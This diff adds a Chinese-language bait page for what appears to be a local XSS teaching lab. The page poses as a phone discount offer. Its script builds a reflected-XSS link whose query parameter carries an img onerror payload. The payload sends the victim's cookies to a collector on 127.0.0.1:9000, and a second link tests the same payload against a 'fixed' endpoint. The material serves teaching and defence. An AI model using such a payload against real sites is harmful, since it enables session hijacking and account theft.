@@ -1,0 +1,18 @@
+<!doctype html>
+<html lang="zh">
+<head><meta charset="utf-8"><title>限时优惠</title><link rel="stylesheet" href="/common.css"></head>
+<body class="evil"><main>
+<h1>限时优惠，手机 1 折！</h1>
+<p>攻击者在论坛、邮件里放了下面这些链接。鼠标悬停看看真实地址：域名都是正规网站 localhost:8000，所以很难察觉。</p>
+<ul>
+  <li><a id="l1">点这里查看优惠手机</a>（反射型 XSS，偷 Cookie）</li>
+  <li><a id="l2">点这里查看优惠手机（修复版网站）</a></li>
+</ul>
+<p>点完以后，回到 <a href="/">收集器</a> 看看收到了什么。</p>
+<script>
+  // 构造恶意链接：q 参数里藏着一段会把 Cookie 发给攻击者的代码
+  const payload = '<img src=x onerror="new Image().src=\'http://127.0.0.1:9000/collect?d=\'+encodeURIComponent(document.cookie)">';
+  document.getElementById('l1').href = 'http://localhost:8000/xss/search?q=' + encodeURIComponent('手机' + payload);
+  document.getElementById('l2').href = 'http://localhost:8000/xss/search-safe?q=' + encodeURIComponent('手机' + payload);
+</script>
+</main></body></html>
